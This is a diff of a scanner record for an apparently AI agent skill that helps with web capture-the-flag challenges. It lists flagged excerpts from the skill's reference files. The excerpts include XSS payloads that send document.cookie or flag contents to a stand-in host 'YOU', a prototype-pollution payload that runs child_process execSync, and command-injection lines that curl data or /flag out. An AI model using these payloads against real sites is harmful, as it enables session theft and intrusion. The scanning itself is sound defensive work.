@@ -7,13 +7,13 @@
   "description": "Use when a challenge is a web application: a URL or host:port to attack, a login form, an admin bot, a source zip or Dockerfile for a website; when the user mentions SQLi, XSS, SSTI, LFI/RFI, XXE, SSRF, deserialization, JWT or session tokens, IDOR, CSRF, GraphQL, file upload, cookie stealing, CORS or CSP, request smuggling; or when a flag should be extracted from a website, and for white-box source review of challenge web apps.",
   "stars": 81,
   "category": "other",
-  "commit": "4e1a79476fa3b2652f638fd407a4587493d81caa",
+  "commit": "b833d7c533f97c334c919fe3e138b88740060a8f",
   "contentHash": "2ea60f65d7ddfe9b78b1a9b6709cb59443dc3699204c4369b61c2aadc5e0d3e0",
   "repoCreatedAt": "2026-03-19T14:52:16Z",
   "alsoFoundIn": [],
   "status": "ok",
   "incomplete": true,
-  "scannedAt": "2026-11-26T11:36:54.718Z",
+  "scannedAt": "2026-12-03T01:11:19.258Z",
   "scan": {
     "findings": [
       {
@@ -59,53 +59,174 @@
       },
       {
         "ruleId": "downloads-code",
-        "file": "skills/chains/riegan-ctf-web/references/auth.md",
-        "line": 42,
-        "excerpt": "`uv pip install --python .venv/bin/python pycryptodomex`):",
+        "file": "skills/chains/riegan-ctf-web/TRUST.auto.yaml",
+        "line": 35,
+        "excerpt": "- 'pattern: pip install'",
         "disclosed": false,
         "automatic": false
       },
       {
         "ruleId": "network",
-        "file": "skills/chains/riegan-ctf-web/references/auth.md",
-        "line": 64,
-        "excerpt": "curl -s -c jar.txt \"$base/login\" -d 'user=a&pass=b'",
+        "file": "skills/chains/riegan-ctf-web/TRUST.auto.yaml",
+        "line": 47,
+        "excerpt": "- 'pattern: fetch(''http://'",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": []
+      },
+      {
+        "ruleId": "downloads-code",
+        "file": "skills/chains/riegan-ctf-web/TRUST.auto.yaml",
+        "line": 77,
+        "excerpt": "- 'scan: no curl|sh / wget|sh pattern matched'",
+        "disclosed": false,
+        "automatic": false
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 13,
+        "excerpt": "| HTML body | `<script>fetch('http://YOU/?c='+document.cookie)</script>` |",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": [
+          "you"
+        ]
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 14,
+        "excerpt": "| Inside an attribute | `\"><svg onload=fetch('http://YOU/'+document.cookie)>` |",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": [
+          "you"
+        ]
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 15,
+        "excerpt": "| Inside JS string | `';fetch('http://YOU/'+document.cookie);//` (mind JSON escaping) |",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": [
+          "you"
+        ]
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 16,
+        "excerpt": "| URL/redirect param | `javascript:fetch('http://YOU/'+document.cookie)` (needs anchor click) |",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": [
+          "you"
+        ]
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 40,
+        "excerpt": "new WebSocket('ws://YOU:8080').onopen=e=>e.target.send(document.cookie)",
         "disclosed": true,
         "automatic": false,
         "hosts": []
       },
       {
         "ruleId": "network",
-        "file": "skills/chains/riegan-ctf-web/references/auth.md",
-        "line": 65,
-        "excerpt": "curl -s -b jar.txt \"$base/profile\"",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 47,
+        "excerpt": "fetch('/api/flag').then(r=>r.text()).then(t=>new Image().src='http://YOU:8080/?f='+btoa(t))",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": [
+          "you"
+        ]
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 49,
+        "excerpt": "fetch('/admin/flag',{method:'POST'}).then(r=>r.text()).then(t=>location='http://YOU:8080/?f='+encodeURIComponent(t))",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": [
+          "you"
+        ]
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 59,
+        "excerpt": "Read the policy from the response header (`curl -s -D - -o /dev/null \"$URL\" | grep -i content-security`) or `<meta http-equiv=\"Content-Security-Policy\">`.",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": []
+      },
+      {
+        "ruleId": "shell",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 89,
+        "excerpt": "Server-side (Node): pollute `child_process`-adjacent options, then wait for any",
+        "disclosed": true,
+        "automatic": false
+      },
+      {
+        "ruleId": "shell",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 93,
+        "excerpt": "{\"__proto__\": {\"NODE_OPTIONS\": \"--require /proc/self/environ\", \"argv0\": \"console.log(require(\\\"child_process\\\").execSync(\\\"id\\\").toString())//\"}}",
+        "disclosed": true,
+        "automatic": false
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 115,
+        "excerpt": "fetch('/log').then(...)   // or relay results back via your own channel",
         "disclosed": true,
         "automatic": false,
         "hosts": []
       },
       {
         "ruleId": "network",
-        "file": "skills/chains/riegan-ctf-web/references/auth.md",
-        "line": 95,
-        "excerpt": "s = requests.Session(); s.cookies.set('session', 'ATTACKER')",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 126,
+        "excerpt": "curl -s -D - -o /dev/null -H \"Origin: https://evil.com\" \"$base/api/secret\" | grep -i access-control",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": [
+          "evil.com"
+        ]
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 137,
+        "excerpt": "fetch('https://target/api/secret', {credentials:'include'})",
+        "disclosed": true,
+        "automatic": false,
+        "hosts": [
+          "target"
+        ]
+      },
+      {
+        "ruleId": "network",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 176,
+        "excerpt": "curl -s -D - -o /dev/null -H \"$h\" \"$base/\" | grep -iE 'location|example|access-control|x-forwarded'",
         "disclosed": true,
         "automatic": false,
         "hosts": []
       },
       {
         "ruleId": "network",
-        "file": "skills/chains/riegan-ctf-web/references/auth.md",
-        "line": 107,
-        "excerpt": "curl -s \"$base/register\" -H 'Content-Type: application/json' \\",
-        "disclosed": true,
-        "automatic": false,
-        "hosts": []
-      },
-      {
-        "ruleId": "network",
-        "file": "skills/chains/riegan-ctf-web/references/auth.md",
-        "line": 130,
-        "excerpt": "sessions = [requests.Session() for _ in range(N)]     # pre-auth all of them first",
+        "file": "skills/chains/riegan-ctf-web/references/client.md",
+        "line": 201,
+        "excerpt": "SSRF allowlists that follow redirects. Test: `curl -s -D - -o /dev/null \"$base/r?next=//you.example\" | grep -i location`.",
         "disclosed": true,
         "automatic": false,
         "hosts": []
@@ -156,26 +277,6 @@
         "hosts": []
       },
       {
-        "ruleId": "network",
-        "file": "skills/chains/riegan-ctf-web/references/injection.md",
-        "line": 125,
-        "excerpt": "; curl http://<interactsh-domain>/$(id -u)",
-        "disclosed": true,
-        "automatic": false,
-        "hosts": []
-      },
-      {
-        "ruleId": "network",
-        "file": "skills/chains/riegan-ctf-web/references/injection.md",
-        "line": 131,
-        "excerpt": "mail it, `curl -d @/flag http://you/`, DNS char-by-char (`$(cut -c1 /flag).x.oast.sh`).",
-        "disclosed": true,
-        "automatic": false,
-        "hosts": [
-          "you"
-        ]
-      },
-      {
         "ruleId": "shell",
         "file": "skills/chains/riegan-ctf-web/references/injection.md",
         "line": 158,
@@ -192,27 +293,24 @@
         "automatic": false
       },
       {
-        "ruleId": "network",
-        "file": "skills/chains/riegan-ctf-web/references/injection.md",
-        "line": 199,
-        "excerpt": "${\"\".getClass().forName(\"java.lang.Runtime\").getMethod(\"exec\",\"\".getClass()).invoke(\"\".getClass().forName(\"java.lang.Runtime\").getMethod(\"getRuntime\").invoke(nu",
-        "disclosed": true,
-        "automatic": false,
-        "hosts": [
-          "you"
-        ]
+        "ruleId": "downloads-code",
+        "file": "skills/chains/riegan-ctf-web/references/recon.md",
+        "line": 174,
+        "excerpt": "uv pip install --python .venv/bin/python arjun",
+        "disclosed": false,
+        "automatic": false
       }
     ],
     "findingTotals": {
-      "network": 14,
-      "shell": 3,
-      "downloads-code": 4
+      "network": 34,
+      "shell": 5,
+      "downloads-code": 6
     },
     "score": 79,
     "band": "review",
     "rulesVersion": "1.3.0",
-    "filesScanned": 3,
-    "filesSkipped": 8
+    "filesScanned": 6,
+    "filesSkipped": 5
   },
   "history": [
     {
@@ -248,6 +346,12 @@
     {
       "commit": "4e1a79476fa3b2652f638fd407a4587493d81caa",
       "scannedAt": "2026-11-26T11:36:54.718Z",
+      "score": 79,
+      "rulesVersion": "1.3.0"
+    },
+    {
+      "commit": "b833d7c533f97c334c919fe3e138b88740060a8f",
+      "scannedAt": "2026-12-03T01:11:19.258Z",
       "score": 79,
       "rulesVersion": "1.3.0"
     }
